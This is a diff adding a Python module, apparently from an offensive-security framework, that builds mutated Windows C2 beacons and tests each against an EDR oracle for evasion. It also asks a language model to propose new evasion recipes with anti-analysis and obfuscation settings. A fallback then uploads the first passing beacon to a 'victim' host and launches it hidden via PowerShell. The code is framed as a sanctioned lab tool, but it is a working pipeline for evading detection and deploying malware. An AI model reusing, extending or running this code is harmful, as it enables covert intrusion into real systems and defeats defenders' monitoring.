@@ -1,0 +1,411 @@
+"""Mutation engine orchestration, promotion and Windows fallback entrypoint."""
+
+from __future__ import annotations
+
+import json
+import re
+import secrets
+import time
+from collections.abc import Callable
+from dataclasses import dataclass, field, replace
+from datetime import UTC, datetime
+from pathlib import Path
+from typing import Any
+
+from modules.beacon_mutation.oracle import LabOracle, OracleDecision
+from modules.beacon_mutation.recipes import (
+    SCHEMA_ID,
+    BeaconMutationRecipe,
+    RecipeStore,
+    RecipeValidationError,
+    load_recipe,
+    render_recipe,
+    validate_recipe,
+)
+from modules.beacon_mutation.sandbox import CandidateArtifacts, SandboxBuilder
+
+FALLBACK_FLAG = "loop_windows_mutation_fallback"
+MAX_CANDIDATES = 6
+MAX_SECONDS = 3600.0
+DEFAULT_GOAL = "situational awareness and safe data discovery"
+
+
+@dataclass
+class MutationReport:
+    """Summary of one mutation run."""
+
+    run_id: str
+    accepted: bool = False
+    profile_id: str = ""
+    recipe: BeaconMutationRecipe | None = None
+    reason: str = ""
+    candidates: list[dict[str, Any]] = field(default_factory=list)
+    candidates_dir: list[str] = field(default_factory=list)
+    started_at: str = ""
+    finished_at: str = ""
+    elapsed_s: float = 0.0
+    best_artifact: CandidateArtifacts | None = None
+
+    def to_mapping(self) -> dict[str, Any]:
+        """Serialize the report without leaking binary content."""
+        return {
+            "run_id": self.run_id,
+            "accepted": self.accepted,
+            "profile_id": self.profile_id,
+            "recipe": self.recipe.to_mapping() if self.recipe else None,
+            "reason": self.reason,
+            "candidates": list(self.candidates),
+            "started_at": self.started_at,
+            "finished_at": self.finished_at,
+            "elapsed_s": round(self.elapsed_s, 3),
+        }
+
+
+def _default_recipes() -> list[BeaconMutationRecipe]:
+    return [
+        validate_recipe(
+            {
+                "schema": SCHEMA_ID,
+                "id": "windows_lab_baseline",
+                "description": "Lab build with VM checks skipped and per-build randomized nonce/key/jitter.",
+                "params": {
+                    "anti_analysis": {
+                        "skip_debugger": 1,
+                        "skip_bios": 1,
+                        "skip_uptime": 1,
+                        "skip_ram": 1,
+                        "allow_vm_build": True,
+                        "lab_insecure_tls": True,
+                    }
+                },
+                "randomize": True,
+            }
+        )
+    ]
+
+
+class MutationEngine:
+    """Search recipes, build sandbox candidates, evaluate and promote winners."""
+
+    def __init__(
+        self,
+        *,
+        store: RecipeStore | None = None,
+        builder: SandboxBuilder | None = None,
+        oracle_factory: Callable[..., LabOracle] | None = None,
+        llm_complete: Callable[[str, int], str] | None = None,
+        max_candidates: int | None = None,
+        max_seconds: float | None = None,
+        log: Callable[[str], None] = print,
+    ) -> None:
+        self.store = store or RecipeStore()
+        self.builder = builder or SandboxBuilder(store=self.store)
+        self.oracle_factory = oracle_factory
+        self.llm_complete = llm_complete
+        self.max_candidates = int(max_candidates or MAX_CANDIDATES)
+        self.max_seconds = float(max_seconds or MAX_SECONDS)
+        self.log = log
+
+    def _recipes(self, preferred: str) -> list[BeaconMutationRecipe]:
+        wanted = str(preferred or "").strip().lower()
+        seeds = self.store.list_seeds()
+        profiles = self.store.list_profiles()
+        pool = seeds + profiles or _default_recipes()
+        if wanted:
+            found = [recipe for recipe in pool if recipe.id == wanted]
+            if found:
+                return found[:1]
+            path = Path(wanted)
+            if path.is_file():
+                return [load_recipe(path)]
+            raise RecipeValidationError(f"recipe not found: {preferred}")
+        return pool or _default_recipes()
+
+    def run(
+        self,
+        *,
+        target: str,
+        payload: dict[str, Any],
+        sessions_dir: Path,
+        edr_name: str = "",
+        recipe_id: str = "",
+        budget: dict[str, int] | None = None,
+        baseline: dict[str, Any] | None = None,
+    ) -> MutationReport:
+        """Run a bounded mutation search and promote the first accepted recipe."""
+        run_id = f"mut_{datetime.now(UTC).strftime('%Y%m%d_%H%M%S')}_{secrets.token_hex(3)}"
+        started = time.monotonic()
+        report = MutationReport(
+            run_id=run_id,
+            started_at=datetime.now(UTC).isoformat(),
+        )
+        max_candidates = min(
+            self.max_candidates,
+            int((budget or {}).get("max_candidates", self.max_candidates) or self.max_candidates),
+        )
+        max_seconds = min(self.max_seconds, float((budget or {}).get("max_seconds", self.max_seconds) or self.max_seconds))
+        try:
+            queue = list(self._recipes(recipe_id))
+        except Exception as exc:
+            report.reason = str(exc)[:200]
+            report.finished_at = datetime.now(UTC).isoformat()
+            return report
+        if not queue:
+            queue = _default_recipes()
+        try:
+            from modules import edr_targets
+
+            machine, _machine_error = edr_targets.resolve_machine(target, payload)
+            build_payload_base = edr_targets.prepare_payload_for_machine(machine, payload)
+            if build_payload_base.get("c2_bind_address") != payload.get("c2_bind_address"):
+                self.log(
+                    f"[mutation] C2 relay: {payload.get('c2_bind_address')} -> "
+                    f"{build_payload_base.get('c2_bind_address')} for {machine.name if machine else target}"
+                )
+        except Exception:
+            build_payload_base = dict(payload)
+        seen: set[str] = set()
+        index = 0
+        while queue and index < max_candidates:
+            if time.monotonic() - started >= max_seconds:
+                report.reason = "mutation budget exhausted (time)"
+                break
+            recipe = queue.pop(0)
+            cache_key = recipe.digest()
+            if cache_key in seen:
+                continue
+            seen.add(cache_key)
+            index += 1
+            candidate_id = f"cand_{index:02d}"
+            candidate_payload = dict(build_payload_base)
+            candidate_payload["beacon_client_id"] = f"lzmut_{run_id[-6:]}_{index:02d}"
+            row: dict[str, Any] = {"candidate_id": candidate_id, "recipe_id": recipe.id}
+            try:
+                candidate = self.builder.prepare(
+                    recipe,
+                    candidate_payload,
+                    Path(sessions_dir),
+                    run_id,
+                    candidate_id,
+                )
+                row.update(
+                    {
+                        "seed": candidate.seed,
+                        "nonce": candidate.nonce,
+                        "client_id": candidate.client_id,
+                        "hashes": candidate.hashes(),
+                    }
+                )
+                oracle = self._oracle(target, sessions_dir, candidate_payload, edr_name)
+                decision = oracle.evaluate(candidate, self.log, baseline=baseline)
+            except Exception as exc:
+                decision = OracleDecision(accepted=False, reasons=(f"{type(exc).__name__}: {str(exc)[:180]}",))
+                candidate = None
+            row["decision"] = decision.to_mapping()
+            report.candidates.append(row)
+            self.store.append_report(run_id, row)
+            self.log(f"[mutation] {candidate_id} recipe={recipe.id} accepted={decision.accepted} reasons={decision.reasons}")
+            if decision.accepted and candidate is not None:
+                self.store.save_profile(recipe)
+                report.accepted = True
+                report.profile_id = recipe.id
+                report.recipe = recipe
+                report.best_artifact = candidate
+                report.reason = "candidate passed static, EDR, check-in and beacon-loop gates"
+                break
+            if self.llm_complete is not None and index < max_candidates:
+                proposal = self._llm_proposal(recipe, decision, index + 1)
+                if proposal is not None and proposal.digest() not in seen:
+                    queue.append(proposal)
+        report.finished_at = datetime.now(UTC).isoformat()
+        report.elapsed_s = time.monotonic() - started
+        if not report.accepted and not report.reason:
+            report.reason = "no candidate passed the acceptance gates"
+        return report
+
+    def _oracle(self, target: str, sessions_dir: Path, payload: dict[str, Any], edr_name: str) -> LabOracle:
+        if self.oracle_factory is not None:
+            return self.oracle_factory(
+                target=target,
+                sessions_dir=sessions_dir,
+                payload=payload,
+                edr_name=edr_name,
+            )
+        return LabOracle(target=target, sessions_dir=Path(sessions_dir), payload=payload, edr_name=edr_name)
+
+    def _llm_proposal(
+        self,
+        previous: BeaconMutationRecipe,
+        decision: OracleDecision,
+        index: int,
+    ) -> BeaconMutationRecipe | None:
+        if self.llm_complete is None:
+            return None
+        prompt = (
+            "You are improving a Windows beacon build recipe inside a sanctioned lab.\n"
+            "Return ONLY one YAML document with schema lazyown.beacon-mutation/v1.\n"
+            "Allowed params: anti_analysis, sleep_base_ms, min_jitter_pct, max_jitter_pct, "
+            "sleep_obfuscation, malleable_route, user_agent, user_agent_1..3, xor_key_hex, output_name.\n"
+            "Patches require path, sha256 of the base file and a valid unified diff.\n"
+            f"Previous recipe:\n{json.dumps(previous.to_mapping(), sort_keys=True)[:6000]}\n"
+            f"Oracle result:\n{json.dumps(decision.to_mapping(), sort_keys=True)[:3000]}\n"
+            "Keep changes minimal, valid and reproducible. Use id windows_llm_candidate_"
+            f"{index}.\n"
+        )
+        try:
+            reply = str(self.llm_complete(prompt, 1200) or "")
+        except Exception:
+            return None
+        text = reply.strip()
+        if text.startswith("```"):
+            text = re.sub(r"^```(?:yaml|yml)?\s*|\s*```$", "", text, flags=re.S).strip()
+        try:
+            import yaml
+
+            data = yaml.safe_load(text)
+            recipe = validate_recipe(data)
+        except Exception:
+            return None
+        return recipe
+
+
+def fallback_enabled(payload: dict[str, Any] | None = None) -> bool:
+    """Return whether the last-resort mutation fallback is armed."""
+    data = payload or {}
+    value = data.get(FALLBACK_FLAG)
+    if isinstance(value, bool):
+        return value
+    return str(value or "").strip().lower() in ("1", "true", "yes", "on")
+
+
+def _deploy_artifact_to_guest(
+    candidate: CandidateArtifacts,
+    payload: dict[str, Any],
+    recipe: BeaconMutationRecipe | None,
+    log: Callable[[str], None],
+    machine: Any = None,
+) -> bool:
+    from modules import edr_targets
+
+    if machine is None:
+        machine, _machine_error = edr_targets.resolve_machine(str(payload.get("rhost", "") or ""), payload)
+    if machine is None:
+        log("[mutation] guest deploy failed: target machine could not be resolved")
+        return False
+    safe_id = re.sub(r"[^A-Za-z0-9_]", "_", candidate.client_id)[:48] or "lazyown_mutant"
+    guest_path = f"C:\\Windows\\Temp\\{safe_id}.exe"
+    upload_ok, upload_out = edr_targets.guest_upload(machine, candidate.beacon_path, guest_path, payload)
+    if not upload_ok:
+        log(f"[mutation] guest upload failed: {str(upload_out)[-200:]}")
+        return False
+    env = dict(render_recipe(recipe, seed=candidate.seed).env) if recipe is not None else {}
+    anti = dict(payload.get("anti_analysis") or {})
+    flags = []
+    for env_key, field_name in (
+        ("AA_SKIP_DEBUGGER", "skip_debugger"),
+        ("AA_SKIP_BIOS", "skip_bios"),
+        ("AA_SKIP_UPTIME", "skip_uptime"),
+        ("AA_SKIP_RAM", "skip_ram"),
+    ):
+        value = env.get(env_key)
+        if value is None:
+            value = 1 if anti.get(field_name) else 0
+        flags.append(f"$env:{env_key}='{value}';")
+    script = f"{' '.join(flags)} Start-Process -FilePath '{guest_path}' -WindowStyle Hidden"
+    launched, launch_out = edr_targets.guest_exec_powershell(machine, script, 120, payload)
+    if not launched:
+        log(f"[mutation] guest launch failed: {str(launch_out)[-200:]}")
+        return False
+    log(f"[mutation] mutated beacon launched on guest: {guest_path} (client={candidate.client_id})")
+    return True
+
+
+def run_windows_mutation_fallback(
+    payload: dict[str, Any],
+    tlog: Callable[[str], None],
+    sessions_dir: Path,
+    target: str,
+    client_id: str = "",
+    *,
+    store: RecipeStore | None = None,
+    builder: SandboxBuilder | None = None,
+    llm_complete: Callable[[str, int], str] | None = None,
+) -> bool:
+    """Last-resort Windows fallback: promote/build/deploy a mutated beacon.
+
+    Args:
+        payload: Live payload mapping.
+        tlog: Log callback.
+        sessions_dir: Live sessions directory.
+        target: Victim address.
+        client_id: Expected handoff client id; when omitted a fresh id is used.
+        store: Optional recipe store override (tests).
+        builder: Optional sandbox builder override (tests).
+        llm_complete: Optional LLM callback for recipe mutation proposals.
+
+    Returns:
+        True when a candidate was accepted (or an existing profile deployed).
+    """
+    if not fallback_enabled(payload):
+        return False
+    store = store or RecipeStore()
+    builder = builder or SandboxBuilder(store=store)
+    expected_id = str(client_id or payload.get("beacon_client_id", "") or "lazyown_auto").strip()
+    try:
+        profile = store.latest_profile()
+        from modules import edr_targets
+
+        machine, _machine_error = edr_targets.resolve_machine(target, payload)
+        base_payload = edr_targets.prepare_payload_for_machine(machine, payload)
+        if profile is not None:
+            tlog(f"[handoff] mutation fallback: deploying promoted profile {profile.id}")
+            deploy_payload = dict(base_payload)
+            deploy_payload["beacon_client_id"] = expected_id
+            deploy_recipe = replace(profile, params={**profile.params, "client_id_suffix": ""})
+            candidate = builder.prepare(
+                deploy_recipe,
+                deploy_payload,
+                sessions_dir,
+                f"fallback_{datetime.now(UTC).strftime('%Y%m%d_%H%M%S')}",
+                "profile",
+            )
+            return _deploy_artifact_to_guest(candidate, deploy_payload, profile, tlog, machine)
+        engine = MutationEngine(
+            store=store,
+            builder=builder,
+            llm_complete=llm_complete,
+            log=tlog,
+        )
+        report = engine.run(
+            target=target,
+            payload=payload,
+            sessions_dir=sessions_dir,
+            recipe_id="",
+        )
+        if not report.accepted or report.recipe is None or report.best_artifact is None:
+            tlog(f"[handoff] mutation fallback found no viable beacon: {report.reason}")
+            return False
+        deploy_payload = dict(base_payload)
+        deploy_payload["beacon_client_id"] = expected_id
+        deploy_recipe = replace(report.recipe, params={**report.recipe.params, "client_id_suffix": ""})
+        candidate = builder.prepare(
+            deploy_recipe,
+            deploy_payload,
+            sessions_dir,
+            f"deploy_{report.run_id[-8:]}",
+            "winner",
+            seed=report.best_artifact.seed,
+        )
+        return _deploy_artifact_to_guest(candidate, deploy_payload, report.recipe, tlog, machine)
+    except Exception as exc:
+        tlog(f"[handoff] mutation fallback error: {str(exc)[:200]}")
+        return False
+
+
+__all__ = [
+    "FALLBACK_FLAG",
+    "MutationEngine",
+    "MutationReport",
+    "fallback_enabled",
+    "run_windows_mutation_fallback",
+]
